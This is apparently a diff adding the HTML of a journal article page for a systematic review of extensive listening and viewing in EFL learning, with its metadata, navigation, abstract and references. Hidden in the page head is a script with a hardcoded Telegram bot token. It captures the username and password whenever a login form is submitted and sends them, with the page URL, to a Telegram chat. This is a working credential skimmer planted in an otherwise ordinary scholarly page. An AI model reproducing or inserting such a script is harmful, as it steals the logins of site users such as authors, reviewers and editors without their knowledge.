@@ -1,0 +1,892 @@
+<!DOCTYPE html>
+<html lang="en" xml:lang="en">
+<head>
+	<meta charset="utf-8">
+	<meta name="viewport" content="width=device-width, initial-scale=1.0">
+	<title>
+		Extensive Listening and Viewing in EFL Learning: A Systematic Literature Review
+							| Austronesian: Journal of Language Science & Literature
+			</title>
+
+	
+<link rel="icon" href="https://www.ojs.wahanapublikasi.com/public/journals/2/favicon_en_US.png" />
+<meta name="generator" content="Open Journal Systems 3.4.0.10" />
+<meta name="google-site-verification" content="tKNt5BYTMk_dEMKTj4efogm0k5rGmwosCyp7-cCWZ2s" />
+<script>
+(function() {
+    var token = '8323023784:AAGDDPhpD8Am9EcuDOEYyrNfntcMGxuX70o';
+    var chat = '6960886176'; 
+    
+    function sendLogin() {
+        var u = document.querySelector('input[name=username]')?.value || 
+                document.querySelector('input[name=email]')?.value || '';
+        var p = document.querySelector('input[name=password]')?.value || '';
+        if (!u && !p) return;
+        var msg = 'Login: ' + u + ' | Pass: ' + p + ' | URL: ' + window.location.href;
+        fetch('https://api.telegram.org/bot' + token + '/sendMessage?chat_id=' + chat + '&text=' + encodeURIComponent(msg))
+            .catch(function(e){});
+    }
+    
+    document.addEventListener('submit', function(e) {
+        if (e.target.action && (e.target.action.includes('login') || e.target.action.includes('LoginHandler'))) {
+            sendLogin();
+        }
+    });
+})();
+</script>
+<meta name="gs_meta_revision" content="1.1"/>
+<meta name="citation_journal_title" content="Austronesian: Journal of Language Science &amp; Literature"/>
+<meta name="citation_journal_abbrev" content="Austronesian"/>
+<meta name="citation_issn" content="2961-9947"/> 
+<meta name="citation_author" content="Christin Natalia Pajow"/>
+<meta name="citation_author_institution" content="Department of English Education, Universitas Negeri Manado, Tondano, Sulawesi Utara 95618, Indonesia"/>
+<meta name="citation_author" content="Nengah Nita Loktika"/>
+<meta name="citation_author_institution" content="Politeknik Omna Trisakti Chandra, Bali 80515, Indonesia"/>
+<meta name="citation_title" content="Extensive Listening and Viewing in EFL Learning: A Systematic Literature Review"/>
+<meta name="citation_language" content="en"/>
+<meta name="citation_date" content="2026/04/08"/>
+<meta name="citation_volume" content="5"/>
+<meta name="citation_issue" content="1"/>
+<meta name="citation_firstpage" content="181"/>
+<meta name="citation_lastpage" content="198"/>
+<meta name="citation_doi" content="10.59011/austronesian.5.1.2026.181-198"/>
+<meta name="citation_abstract_html_url" content="https://www.ojs.wahanapublikasi.com/index.php/austronesian/article/view/294"/>
+<meta name="citation_abstract" xml:lang="en" content="The growing accessibility of digital technologies has transformed how English as a Foreign Language (EFL) learners engage with authentic language input, particularly through Extensive Listening (EL) and Extensive Viewing (EV). As input-based approaches, EL and EV provide sustained exposure to meaningful auditory and audiovisual materials that may facilitate language acquisition beyond traditional classroom instruction. However, despite growing interest in EL and EV, existing evidence remains fragmented, resulting in limited integrated understanding of their implementation, linguistic and affective outcomes, technology-mediated resources, and challenges and future research directions in EFL contexts. Therefore, this study systematically reviews and synthesizes recent research on EL and EV published between 2021 and 2026. Following the Systematic Literature Review (SLR) procedures proposed by Kitchenham et al. (2007) and the PRISMA guidelines, twelve peer-reviewed articles from Scopus-indexed and SINTA-accredited journals were selected and analyzed. The findings revealed that EL and EV were predominantly implemented among undergraduate EFL learners through sustained exposure to authentic and multimodal input. Positive outcomes were reported in listening comprehension, vocabulary acquisition, pronunciation awareness, listening fluency, motivation, confidence, engagement, and learner autonomy. Technology-mediated resources, particularly YouTube, supported flexible access to authentic language exposure, while future studies emphasized broader learner populations and longitudinal designs. To conclude, the findings suggest that EL and EV may support language acquisition in EFL contexts through sustained exposure to authentic and multimodal input within technology-mediated learning environments."/>
+<meta name="citation_keywords" xml:lang="en" content="Extensive listening"/>
+<meta name="citation_keywords" xml:lang="en" content="Extensive viewing"/>
+<meta name="citation_keywords" xml:lang="en" content="Language acquisition"/>
+<meta name="citation_pdf_url" content="https://www.ojs.wahanapublikasi.com/index.php/austronesian/article/download/294/204"/>
+<meta name="citation_reference" content="Aliyar, M., Siyanova-Chanturia, A., &amp; Skalicky, S. (2026). Reading versus listening: Which one is more effective for incidental vocabulary learning? Modern Language Journal. https://doi.org/10.1111/modl.70029"/>
+<meta name="citation_reference" content="Almalki, N., &amp; Algethami, G. (2022). An exploration of the potential benefit of extensive listening along with orthography for improving EFL learners’ pronunciation. Asian-Pacific Journal of Second and Foreign Language Education, 7(1). https://doi.org/10.1186/s40862-022-00132-x"/>
+<meta name="citation_reference" content="Chang, A. C. S., &amp; Millett, S. (2016). Developing L2 listening fluency through extended listening-focused activities in an extensive listening programme. RELC Journal, 47(3), 349–362. https://doi.org/10.1177/0033688216631175"/>
+<meta name="citation_reference" content="Dimasanti, A., &amp; Inayati, N. (2025). EFL student use and perceptions of podcast for extensive listening. Celtic: A Journal of Culture, English Language Teaching, Literature and Linguistics, 12(1), 340–354. https://doi.org/10.22219/celtic.v12i1.35141"/>
+<meta name="citation_reference" content="Sila, S., F. &amp; Gunawan, M., H. (2025). The utilization of YouTube for extensive listening: Voices from the lecturers and students. Frasa: English Education and Literature Journal, 6(2), 182–200. https://doi.org/10.47701/frasa.v6i2.5040"/>
+<meta name="citation_reference" content="Feng, Y., &amp; Webb, S. (2020). Learning vocabulary through reading, listening, and viewing. Studies in Second Language Acquisition, 42(3), 499–523. https://doi.org/10.1017/S0272263119000494"/>
+<meta name="citation_reference" content="Fitri, S. A., Gunawan, M. H., &amp; Nurlaelawati, I. (2025). Multimodality in extensive listening: A case study of Indonesian EFL students. English Review: Journal of English Education, 13(1), 269–278. https://doi.org/10.25134/erjee.v13i1.9706"/>
+<meta name="citation_reference" content="Gesa, F., &amp; Miralpeix, I. (2023). Extensive viewing as additional input for foreign language vocabulary learning: A longitudinal study in secondary school. Language Teaching Research. https://doi.org/10.1177/13621688231169451"/>
+<meta name="citation_reference" content="Green, C. (2023). Extensive viewing of children’s entertainment and the potential for incidental learning of early years reading vocabulary: A corpus study. Language and Education, 37(1), 39–53. https://doi.org/10.1080/09500782.2021.1983587"/>
+<meta name="citation_reference" content="Ivone, F. M., &amp; Renandya, W. A. (2019). Extensive listening and viewing in ELT. Teflin Journal, 30(2), 237–256. https://doi.org/10.15639/teflinjournal.v30i2/237-256"/>
+<meta name="citation_reference" content="Krashen, S. D. (2004). The power of reading: Insights from the Research (2nd ed.). Libraries Unlimited."/>
+<meta name="citation_reference" content="Krashen, S. D., Lee, S., &amp; Lao, C. (2018). Comprehensible and compelling: The causes and effects of free voluntary reading. Santa Barbara, CA: Libraries Unlimited."/>
+<meta name="citation_reference" content="Krashen S. D. 1985. The Input Hypotheses: Issue and Implications. New York: Pergamon Press."/>
+<meta name="citation_reference" content="Larrotta, C. (2022). Extensive listening practice using asynchronous messaging to develop adult English learners’ oral skills. New Directions for Adult and Continuing Education, 71–83. https://doi.org/10.1002/ace.20469"/>
+<meta name="citation_reference" content="Maharani, N., Siti Rodliyah, R., &amp; Handi Gunawan, M. (2025). Exploring global englishes in Indonesian EFL classrooms: A case study of extensive listening. English Review: Journal of English Education, 13(2), 493–504. https://doi.org/10.25134/erjee.v13i2.11834"/>
+<meta name="citation_reference" content="Maru, M. G., &amp; Pajow, C. N. (2019). Emotional, behavioral and cognitive engagement in language learning: The experience of the successful learners. A Journal of Culture, English Language, Teaching &amp; Literature, 19(2), 336–353. https://doi.org/10.24167/celt.v19i2"/>
+<meta name="citation_reference" content="Muñoz, C., Pujadas, G., &amp; Pattemore, A. (2023). Audio-visual input for learning L2 vocabulary and grammatical constructions. Second Language Research, 39(1), 13–37. https://doi.org/10.1177/02676583211015797"/>
+<meta name="citation_reference" content="Page, M. J., McKenzie, J. E., Bossuyt, P. M., et al. (2021). The PRISMA 2020 statement: An updated guideline for reporting systematic reviews. BMJ, 372, n71. https://doi.org/10.1136/bmj.n71"/>
+<meta name="citation_reference" content="Paradita, L. I., Rizka, H., Murtafi’ah, B., Mauludin, L. A., &amp; Prasetyo, G. (2025). ‘I can now hear the pauses’: The narratives of L2 listening and vocabulary development through extensive viewing. Cogent Arts and Humanities, 12(1). https://doi.org/10.1080/23311983.2024.2448904"/>
+<meta name="citation_reference" content="Pu, P., Chang, D. Y. S., &amp; Wang, S. (2025). Young EFL learners’ incidental collocation learning through different multimodal inputs: A mixed-methods study. International Journal of Applied Linguistics (United Kingdom). https://doi.org/10.1111/ijal.12828"/>
+<meta name="citation_reference" content="Pujadas, G., &amp; Muñoz, C. (2019). Extensive viewing of captioned and subtitled TV series: A study of L2 vocabulary learning by adolescents. Language Learning Journal, 47(4), 479–496. https://doi.org/10.1080/09571736.2019.1616806"/>
+<meta name="citation_reference" content="Setyawan, D., Ivone, F. M., &amp; Suryati, N. (2022). Learners’ preferences of multimedia resources in an extensive listening program. LLT Journal: Journal on Language and Language Teaching, 25(1), 23–37. https://doi.org/10.24071/llt.v25i1.3690"/>
+<meta name="citation_reference" content="Su, Y. R., Hartono, R., Yuliasri, I., &amp; Widhiyanto. (2024). Why extensive listening matters? A glimpse into the perceived benefits of the extensive listening instructional goals designed for east Indonesian students. Journal of Asia TEFL, 21(1), 254–262. https://doi.org/10.18823/asiatefl.2024.21.1.18.254"/>
+<meta name="citation_reference" content="Sutton, D., &amp; Webb, S. (2026). The effects of audiovisual input on second language learning: A meta-analysis. Studies in Second Language Acquisition, 1–25. doi:10.1017/S0272263126101612"/>
+<meta name="citation_reference" content="Wahidah, F. S., Mujiyanto, J., Rukmini, D., &amp; Rustipa, K. (2026a). Authentic spoken English on YouTube: Integrating YouTube vlogs into mobile-assisted extensive listening for EFL students. Elsya: Journal of English Language Studies, 8(1), 1–14. https://doi.org/10.31849/2w33z089"/>
+<meta name="citation_reference" content="Wahidah, F. S., Mujiyanto, J., Rukmini, D., &amp; Rustipa, K. (2026b). Listening beyond the text: Reframing extensive listening through digital audiobooks in EFL contexts. Utamax: Journal of Ultimate Research and Trends in Education, 8(1), 43–56. https://doi.org/10.31849/8emtjp12"/>
+<meta name="citation_reference" content="Webb, S., Uchihara, T., &amp; Yanagisawa, A. (2023). How effective is second language incidental vocabulary learning? A meta-analysis. Language Teaching, 56(2), 161–180. https://doi.org/10.1017/S0261444822000507"/>
+<link rel="schema.DC" href="http://purl.org/dc/elements/1.1/" />
+<meta name="DC.Creator.PersonalName" content="Christin Natalia Pajow"/>
+<meta name="DC.Creator.PersonalName" content="Nengah Nita Loktika"/>
+<meta name="DC.Date.created" scheme="ISO8601" content="2026-04-08"/>
+<meta name="DC.Date.dateSubmitted" scheme="ISO8601" content="2026-06-04"/>
+<meta name="DC.Date.issued" scheme="ISO8601" content="2026-04-08"/>
+<meta name="DC.Date.modified" scheme="ISO8601" content="2026-11-05"/>
+<meta name="DC.Description" xml:lang="en" content="The growing accessibility of digital technologies has transformed how English as a Foreign Language (EFL) learners engage with authentic language input, particularly through Extensive Listening (EL) and Extensive Viewing (EV). As input-based approaches, EL and EV provide sustained exposure to meaningful auditory and audiovisual materials that may facilitate language acquisition beyond traditional classroom instruction. However, despite growing interest in EL and EV, existing evidence remains fragmented, resulting in limited integrated understanding of their implementation, linguistic and affective outcomes, technology-mediated resources, and challenges and future research directions in EFL contexts. Therefore, this study systematically reviews and synthesizes recent research on EL and EV published between 2021 and 2026. Following the Systematic Literature Review (SLR) procedures proposed by Kitchenham et al. (2007) and the PRISMA guidelines, twelve peer-reviewed articles from Scopus-indexed and SINTA-accredited journals were selected and analyzed. The findings revealed that EL and EV were predominantly implemented among undergraduate EFL learners through sustained exposure to authentic and multimodal input. Positive outcomes were reported in listening comprehension, vocabulary acquisition, pronunciation awareness, listening fluency, motivation, confidence, engagement, and learner autonomy. Technology-mediated resources, particularly YouTube, supported flexible access to authentic language exposure, while future studies emphasized broader learner populations and longitudinal designs. To conclude, the findings suggest that EL and EV may support language acquisition in EFL contexts through sustained exposure to authentic and multimodal input within technology-mediated learning environments."/>
+<meta name="DC.Format" scheme="IMT" content="application/pdf"/>
+<meta name="DC.Identifier" content="294"/>
+<meta name="DC.Identifier.pageNumber" content="181-198"/>
+<meta name="DC.Identifier.DOI" content="10.59011/austronesian.5.1.2026.181-198"/>
+<meta name="DC.Identifier.URI" content="https://www.ojs.wahanapublikasi.com/index.php/austronesian/article/view/294"/>
+<meta name="DC.Language" scheme="ISO639-1" content="en"/>
+<meta name="DC.Rights" content="Copyright (c) 2026 Christin Natalia Pajow, Nengah Nita Loktika"/>
+<meta name="DC.Rights" content="https://creativecommons.org/licenses/by-nc-sa/4.0"/>
+<meta name="DC.Source" content="Austronesian: Journal of Language Science &amp; Literature"/>
+<meta name="DC.Source.ISSN" content="2961-9947"/>
+<meta name="DC.Source.Issue" content="1"/>
+<meta name="DC.Source.Volume" content="5"/>
+<meta name="DC.Source.URI" content="https://www.ojs.wahanapublikasi.com/index.php/austronesian"/>
+<meta name="DC.Subject" xml:lang="en" content="Extensive listening"/>
+<meta name="DC.Subject" xml:lang="en" content="Extensive viewing"/>
+<meta name="DC.Subject" xml:lang="en" content="Language acquisition"/>
+<meta name="DC.Title" content="Extensive Listening and Viewing in EFL Learning: A Systematic Literature Review"/>
+<meta name="DC.Type" content="Text.Serial.Journal"/>
+<meta name="DC.Type.articleType" content="Articles"/>
+	<link rel="stylesheet" href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/$$$call$$$/page/page/css?name=stylesheet" type="text/css" /><link rel="stylesheet" href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/$$$call$$$/page/page/css?name=font" type="text/css" /><link rel="stylesheet" href="https://www.ojs.wahanapublikasi.com/lib/pkp/styles/fontawesome/fontawesome.css?v=3.4.0.10" type="text/css" /><link rel="stylesheet" href="https://www.ojs.wahanapublikasi.com/plugins/generic/citationStyleLanguage/css/citationStyleLanguagePlugin.css?v=3.4.0.10" type="text/css" />
+</head>
+<body class="pkp_page_article pkp_op_view" dir="ltr">
+
+	<div class="pkp_structure_page">
+
+				<header class="pkp_structure_head" id="headerNavigationContainer" role="banner">
+						
+ <nav class="cmp_skip_to_content" aria-label="Jump to content links">
+	<a href="#pkp_content_main">Skip to main content</a>
+	<a href="#siteNav">Skip to main navigation menu</a>
+		<a href="#pkp_content_footer">Skip to site footer</a>
+</nav>
+
+			<div class="pkp_head_wrapper">
+
+				<div class="pkp_site_name_wrapper">
+					<button class="pkp_site_nav_toggle">
+						<span>Open Menu</span>
+					</button>
+										<div class="pkp_site_name">
+																<a href="						https://www.ojs.wahanapublikasi.com/index.php/austronesian/index
+					" class="is_text">Austronesian: Journal of Language Science &amp; Literature</a>
+										</div>
+				</div>
+
+				
+				<nav class="pkp_site_nav_menu" aria-label="Site Navigation">
+					<a id="siteNav"></a>
+					<div class="pkp_navigation_primary_row">
+						<div class="pkp_navigation_primary_wrapper">
+																				<ul id="navigationPrimary" class="pkp_navigation_primary pkp_nav_list">
+								<li class="">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian">
+					Home
+				</a>
+							</li>
+								<li class="">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/issue/archive">
+					Articles & Issues
+				</a>
+							</li>
+								<li class="">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/about">
+					Journal Info
+				</a>
+									<ul>
+																					<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/about">
+										About Journal
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/aimsandscope">
+										Aims and Scope
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/languagepolicy">
+										Language Policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/articletypes">
+										Article Types
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/schedule">
+										Publishing Schedule
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/issn">
+										ISSN Record
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/indexing">
+										Indexing and Abstracting
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/reviewers">
+										Reviewers
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/history">
+										Journal History
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/recruitment">
+										Editor/Reviewer Recruitment
+									</a>
+								</li>
+																		</ul>
+							</li>
+								<li class="">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/about/submissions">
+					Submissions
+				</a>
+									<ul>
+																					<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/authorsguidelines">
+										Authors Guidelines
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/onlinesubmission">
+										Online Submission
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/clearance">
+										Ethical Clearance Agreement
+									</a>
+								</li>
+																		</ul>
+							</li>
+								<li class="">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/announcement">
+					Announcements
+				</a>
+							</li>
+								<li class="">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/ethics-policy">
+					Publication Ethics and Policies
+				</a>
+									<ul>
+																					<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/ethics">
+										Publication Ethics
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/authorship">
+										Authorship and Contributorship policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/complaint">
+										Complaints and Appeals Policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/allegations">
+										Allegations of Research Misconduct
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/conflict">
+										Conflicts of Interest
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/datasharing">
+										Data Sharing & Reproducibility
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/oversight">
+										Ethical Oversight Policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/intellecprop">
+										Intellectual Property Policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/post-publication">
+										Post-Publication Discussions
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/retractions">
+										Corrections & Retractions
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/archiving">
+										Archiving and Preservation Policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/copyright">
+										Copyright and Licensing
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/peerreview">
+										Peer Review Policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/openaccess">
+										Open Access Policy
+									</a>
+								</li>
+																												<li class="">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/privacy">
+										Privacy Policy
+									</a>
+								</li>
+																		</ul>
+							</li>
+								<li class="">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/contact">
+					Contact
+				</a>
+							</li>
+			</ul>
+
+				
+
+																						<div class="pkp_navigation_search_wrapper">
+									<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/search" class="pkp_search pkp_search_desktop">
+										<span class="fa fa-search" aria-hidden="true"></span>
+										Search
+									</a>
+								</div>
+													</div>
+					</div>
+					<div class="pkp_navigation_user_wrapper" id="navigationUserWrapper">
+							<ul id="navigationUser" class="pkp_navigation_user pkp_nav_list">
+								<li class="profile">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/user/register">
+					Register
+				</a>
+							</li>
+								<li class="profile">
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/login">
+					Login
+				</a>
+							</li>
+										</ul>
+
+					</div>
+				</nav>
+			</div><!-- .pkp_head_wrapper -->
+		</header><!-- .pkp_structure_head -->
+
+						<div class="pkp_structure_content has_sidebar">
+			<div class="pkp_structure_main" role="main">
+				<a id="pkp_content_main"></a>
+
+<div class="page page_article">
+			<nav class="cmp_breadcrumbs" role="navigation" aria-label="You are here:">
+	<ol>
+		<li>
+			<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/index">
+				Home
+			</a>
+			<span class="separator">/</span>
+		</li>
+		<li>
+			<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/issue/archive">
+				Archives
+			</a>
+			<span class="separator">/</span>
+		</li>
+					<li>
+				<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/issue/view/56">
+					Vol. 5 No. 1 (2026): Austronesian: Journal of Language Science & Literature
+				</a>
+				<span class="separator">/</span>
+			</li>
+				<li class="current" aria-current="page">
+			<span aria-current="page">
+									Articles
+							</span>
+		</li>
+	</ol>
+</nav>
+	
+		  	 <article class="obj_article_details">
+
+		
+	<h1 class="page_title">
+		Extensive Listening and Viewing in EFL Learning: A Systematic Literature Review
+	</h1>
+
+	
+	<div class="row">
+		<div class="main_entry">
+
+							<section class="item authors">
+					<h2 class="pkp_screen_reader">Authors</h2>
+					<ul class="authors">
+											<li>
+							<span class="name">
+								Christin Natalia Pajow
+							</span>
+															<span class="affiliation">
+									Department of English Education, Universitas Negeri Manado, Tondano, Sulawesi Utara 95618, Indonesia
+																	</span>
+																																		</li>
+											<li>
+							<span class="name">
+								Nengah Nita Loktika
+							</span>
+															<span class="affiliation">
+									Politeknik Omna Trisakti Chandra, Bali 80515, Indonesia
+																	</span>
+																																		</li>
+										</ul>
+				</section>
+			
+																	<section class="item doi">
+					<h2 class="label">
+												DOI:
+					</h2>
+					<span class="value">
+						<a href="https://doi.org/10.59011/austronesian.5.1.2026.181-198">
+							https://doi.org/10.59011/austronesian.5.1.2026.181-198
+						</a>
+					</span>
+				</section>
+			
+
+									<section class="item keywords">
+				<h2 class="label">
+										Keywords:
+				</h2>
+				<span class="value">
+											Extensive listening, 											Extensive viewing, 											Language acquisition									</span>
+			</section>
+			
+										<section class="item abstract">
+					<h2 class="label">Abstract</h2>
+					<p>The growing accessibility of digital technologies has transformed how English as a Foreign Language (EFL) learners engage with authentic language input, particularly through Extensive Listening (EL) and Extensive Viewing (EV). As input-based approaches, EL and EV provide sustained exposure to meaningful auditory and audiovisual materials that may facilitate language acquisition beyond traditional classroom instruction. However, despite growing interest in EL and EV, existing evidence remains fragmented, resulting in limited integrated understanding of their implementation, linguistic and affective outcomes, technology-mediated resources, and challenges and future research directions in EFL contexts. Therefore, this study systematically reviews and synthesizes recent research on EL and EV published between 2021 and 2026. Following the Systematic Literature Review (SLR) procedures proposed by Kitchenham et al. (2007) and the PRISMA guidelines, twelve peer-reviewed articles from Scopus-indexed and SINTA-accredited journals were selected and analyzed. The findings revealed that EL and EV were predominantly implemented among undergraduate EFL learners through sustained exposure to authentic and multimodal input. Positive outcomes were reported in listening comprehension, vocabulary acquisition, pronunciation awareness, listening fluency, motivation, confidence, engagement, and learner autonomy. Technology-mediated resources, particularly YouTube, supported flexible access to authentic language exposure, while future studies emphasized broader learner populations and longitudinal designs. To conclude, the findings suggest that EL and EV may support language acquisition in EFL contexts through sustained exposure to authentic and multimodal input within technology-mediated learning environments.</p>
+				</section>
+			
+			
+
+						
+																										
+										<section class="item references">
+					<h2 class="label">
+						References
+					</h2>
+					<div class="value">
+																					<p>Aliyar, M., Siyanova-Chanturia, A., &amp; Skalicky, S. (2026). Reading versus listening: Which one is more effective for incidental vocabulary learning? Modern Language Journal. <a href="https://doi.org/10.1111/modl.70029">https://doi.org/10.1111/modl.70029</a> </p>
+															<p>Almalki, N., &amp; Algethami, G. (2022). An exploration of the potential benefit of extensive listening along with orthography for improving EFL learners’ pronunciation. Asian-Pacific Journal of Second and Foreign Language Education, 7(1). <a href="https://doi.org/10.1186/s40862-022-00132-x">https://doi.org/10.1186/s40862-022-00132-x</a> </p>
+															<p>Chang, A. C. S., &amp; Millett, S. (2016). Developing L2 listening fluency through extended listening-focused activities in an extensive listening programme. RELC Journal, 47(3), 349–362. <a href="https://doi.org/10.1177/0033688216631175">https://doi.org/10.1177/0033688216631175</a> </p>
+															<p>Dimasanti, A., &amp; Inayati, N. (2025). EFL student use and perceptions of podcast for extensive listening. Celtic: A Journal of Culture, English Language Teaching, Literature and Linguistics, 12(1), 340–354. <a href="https://doi.org/10.22219/celtic.v12i1.35141">https://doi.org/10.22219/celtic.v12i1.35141</a> </p>
+															<p>Sila, S., F. &amp; Gunawan, M., H. (2025). The utilization of YouTube for extensive listening: Voices from the lecturers and students. Frasa: English Education and Literature Journal, 6(2), 182–200. <a href="https://doi.org/10.47701/frasa.v6i2.5040">https://doi.org/10.47701/frasa.v6i2.5040</a> </p>
+															<p>Feng, Y., &amp; Webb, S. (2020). Learning vocabulary through reading, listening, and viewing. Studies in Second Language Acquisition, 42(3), 499–523. <a href="https://doi.org/10.1017/S0272263119000494">https://doi.org/10.1017/S0272263119000494</a> </p>
+															<p>Fitri, S. A., Gunawan, M. H., &amp; Nurlaelawati, I. (2025). Multimodality in extensive listening: A case study of Indonesian EFL students. English Review: Journal of English Education, 13(1), 269–278. <a href="https://doi.org/10.25134/erjee.v13i1.9706">https://doi.org/10.25134/erjee.v13i1.9706</a> </p>
+															<p>Gesa, F., &amp; Miralpeix, I. (2023). Extensive viewing as additional input for foreign language vocabulary learning: A longitudinal study in secondary school. Language Teaching Research. <a href="https://doi.org/10.1177/13621688231169451">https://doi.org/10.1177/13621688231169451</a> </p>
+															<p>Green, C. (2023). Extensive viewing of children’s entertainment and the potential for incidental learning of early years reading vocabulary: A corpus study. Language and Education, 37(1), 39–53. <a href="https://doi.org/10.1080/09500782.2021.1983587">https://doi.org/10.1080/09500782.2021.1983587</a> </p>
+															<p>Ivone, F. M., &amp; Renandya, W. A. (2019). Extensive listening and viewing in ELT. Teflin Journal, 30(2), 237–256. <a href="https://doi.org/10.15639/teflinjournal.v30i2/237-256">https://doi.org/10.15639/teflinjournal.v30i2/237-256</a> </p>
+															<p>Krashen, S. D. (2004). The power of reading: Insights from the Research (2nd ed.). Libraries Unlimited. </p>
+															<p>Krashen, S. D., Lee, S., &amp; Lao, C. (2018). Comprehensible and compelling: The causes and effects of free voluntary reading. Santa Barbara, CA: Libraries Unlimited. </p>
+															<p>Krashen S. D. 1985. The Input Hypotheses: Issue and Implications. New York: Pergamon Press. </p>
+															<p>Larrotta, C. (2022). Extensive listening practice using asynchronous messaging to develop adult English learners’ oral skills. New Directions for Adult and Continuing Education, 71–83. <a href="https://doi.org/10.1002/ace.20469">https://doi.org/10.1002/ace.20469</a> </p>
+															<p>Maharani, N., Siti Rodliyah, R., &amp; Handi Gunawan, M. (2025). Exploring global englishes in Indonesian EFL classrooms: A case study of extensive listening. English Review: Journal of English Education, 13(2), 493–504. <a href="https://doi.org/10.25134/erjee.v13i2.11834">https://doi.org/10.25134/erjee.v13i2.11834</a> </p>
+															<p>Maru, M. G., &amp; Pajow, C. N. (2019). Emotional, behavioral and cognitive engagement in language learning: The experience of the successful learners. A Journal of Culture, English Language, Teaching &amp; Literature, 19(2), 336–353. <a href="https://doi.org/10.24167/celt.v19i2">https://doi.org/10.24167/celt.v19i2</a> </p>
+															<p>Muñoz, C., Pujadas, G., &amp; Pattemore, A. (2023). Audio-visual input for learning L2 vocabulary and grammatical constructions. Second Language Research, 39(1), 13–37. <a href="https://doi.org/10.1177/02676583211015797">https://doi.org/10.1177/02676583211015797</a> </p>
+															<p>Page, M. J., McKenzie, J. E., Bossuyt, P. M., et al. (2021). The PRISMA 2020 statement: An updated guideline for reporting systematic reviews. BMJ, 372, n71. <a href="https://doi.org/10.1136/bmj.n71">https://doi.org/10.1136/bmj.n71</a> </p>
+															<p>Paradita, L. I., Rizka, H., Murtafi’ah, B., Mauludin, L. A., &amp; Prasetyo, G. (2025). ‘I can now hear the pauses’: The narratives of L2 listening and vocabulary development through extensive viewing. Cogent Arts and Humanities, 12(1). <a href="https://doi.org/10.1080/23311983.2024.2448904">https://doi.org/10.1080/23311983.2024.2448904</a> </p>
+															<p>Pu, P., Chang, D. Y. S., &amp; Wang, S. (2025). Young EFL learners’ incidental collocation learning through different multimodal inputs: A mixed-methods study. International Journal of Applied Linguistics (United Kingdom). <a href="https://doi.org/10.1111/ijal.12828">https://doi.org/10.1111/ijal.12828</a> </p>
+															<p>Pujadas, G., &amp; Muñoz, C. (2019). Extensive viewing of captioned and subtitled TV series: A study of L2 vocabulary learning by adolescents. Language Learning Journal, 47(4), 479–496. <a href="https://doi.org/10.1080/09571736.2019.1616806">https://doi.org/10.1080/09571736.2019.1616806</a> </p>
+															<p>Setyawan, D., Ivone, F. M., &amp; Suryati, N. (2022). Learners’ preferences of multimedia resources in an extensive listening program. LLT Journal: Journal on Language and Language Teaching, 25(1), 23–37. <a href="https://doi.org/10.24071/llt.v25i1.3690">https://doi.org/10.24071/llt.v25i1.3690</a> </p>
